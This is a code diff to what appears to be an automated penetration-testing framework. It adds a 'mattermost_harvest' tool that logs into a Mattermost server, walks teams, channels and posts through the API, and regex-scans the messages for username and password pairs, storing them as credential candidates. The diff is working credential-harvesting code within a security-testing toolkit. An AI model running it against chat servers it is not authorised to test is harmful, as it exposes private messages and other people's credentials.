@@ -65,6 +65,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "windows_privesc_check": windows_privesc_check,
         "hash_crack": hash_crack,
         "ssh_privesc_check": ssh_privesc_check,
+        "mattermost_harvest": mattermost_harvest,
         "exploit_check": exploit_check,
         "exploit_run": exploit_run,
         "credential_validation": credential_validation,
@@ -1224,6 +1225,110 @@ def _strings_16bit(text: str) -> list[str]:
         if 0 < len(line) <= 64 and re.fullmatch(r"[A-Za-z0-9_@./\- ]+", line):
             found.append(line)
     return found[:50]
+
+
+def _mm_curl(ctx: ToolContext, out: Path, host: str, url: str, path: str, token: str | None,
+             filename: str, *, data: str | None = None, timeout: int = 30):
+    argv = ["-sS", "-k", "--max-time", "20"]
+    if token:
+        argv += ["-H", f"Authorization: Bearer {token}"]
+    if data is not None:
+        argv += ["-X", "POST", "-H", "Content-Type: application/json", "-d", data]
+    argv += ["-o", str(out / filename), f"{url}{path}"]
+    return ctx.run(Command(label="mattermost_harvest", tool="curl", argv=argv, targets=[host],
+                           timeout=timeout), out_dir=out)
+
+
+def mattermost_harvest(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target.rstrip("/")
+    username = intent.payload["username"]
+    password = intent.payload["password"]
+    out = ctx.artifact_dir(intent)
+    host = urlparse(url).hostname or url
+    login_body = json.dumps({"login_id": username, "password": password})
+    result = _mm_curl(ctx, out, host, url, "/api/v4/users/login", None, "mm-login.json", data=login_body)
+    if result.status in ("unavailable", "timeout", "cancelled", "scope"):
+        return result
+    token = None
+    if result.succeeded:
+        try:
+            token = json.loads(ctx.read_text(out / "mm-login.json", 512_000)).get("token")
+        except ValueError:
+            token = None
+    if not token:
+        return ToolOutcome(status="ok", summary=f"mattermost harvest: login as {username} failed",
+                           limitations=["mattermost login failed; the credential may be wrong"],
+                           artifacts={"logged_in": False})
+    messages: list[str] = []
+    teams = []
+    r = _mm_curl(ctx, out, host, url, "/api/v4/teams", token, "mm-teams.json")
+    if r.succeeded:
+        try:
+            teams = json.loads(ctx.read_text(out / "mm-teams.json", 1_000_000))
+        except ValueError:
+            teams = []
+    if not isinstance(teams, list):
+        teams = []
+    for team in teams[:2]:
+        tid = team.get("id") if isinstance(team, dict) else None
+        if not tid:
+            continue
+        r2 = _mm_curl(ctx, out, host, url, f"/api/v4/teams/{tid}/channels", token, f"mm-channels-{tid}.json")
+        if not r2.succeeded:
+            continue
+        try:
+            channels = json.loads(ctx.read_text(out / f"mm-channels-{tid}.json", 2_000_000))
+        except ValueError:
+            channels = []
+        if not isinstance(channels, list):
+            continue
+        for channel in channels[:10]:
+            cid = channel.get("id") if isinstance(channel, dict) else None
+            if not cid:
+                continue
+            r3 = _mm_curl(ctx, out, host, url, f"/api/v4/channels/{cid}/posts", token, f"mm-posts-{cid}.json")
+            if not r3.succeeded:
+                continue
+            try:
+                posts = json.loads(ctx.read_text(out / f"mm-posts-{cid}.json", 4_000_000))
+            except ValueError:
+                posts = {}
+            for pid in (posts.get("order") or [])[:20]:
+                post = (posts.get("posts") or {}).get(pid) or {}
+                msg = (post.get("message") or "").strip() if isinstance(post, dict) else ""
+                if msg:
+                    messages.append(msg)
+    creds = _harvest_credentials("\n".join(messages))
+    outcome = ToolOutcome(status="ok", summary=f"mattermost harvest on {host}: {len(creds)} credential candidate(s)",
+                          sensitive=True)
+    for c in creds:
+        outcome.assets.append(AssetCandidate("credential", f"credential:harvested:{host}:{c['username']}",
+                                             {"username": c["username"], "password": c["password"], "host": host,
+                                              "source": "mattermost_harvest", "candidate": True, "valid": None},
+                                             sensitive=True))
+    outcome.facts.append(IntentFact("mattermost.harvest", {"host": host, "credentials": len(creds)},
+                                    "mattermost_harvest"))
+    outcome.artifacts = {"logged_in": True, "credentials": len(creds)}
+    if not creds:
+        outcome.limitations.append("no credential-looking strings found in accessible channels")
+    return outcome
+
+
+def _harvest_credentials(text: str) -> list[dict]:
+    creds = []
+    seen: set[tuple] = set()
+    for m in re.finditer(r"(?i)(user(?:name)?|login)\s*[:=]\s*([A-Za-z0-9._@\-]{1,64})", text):
+        user = m.group(2)
+        window = text[max(0, m.start() - 120):m.start() + 240]
+        pm = re.search(r"(?i)(?:password|passwd|pass)\s*[:=]\s*([^\s,;]{1,128})", window)
+        if not pm:
+            continue
+        key = (user.lower(), pm.group(1))
+        if key in seen:
+            continue
+        seen.add(key)
+        creds.append({"username": user, "password": pm.group(1)})
+    return creds
 
 
 def cmd_injection_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
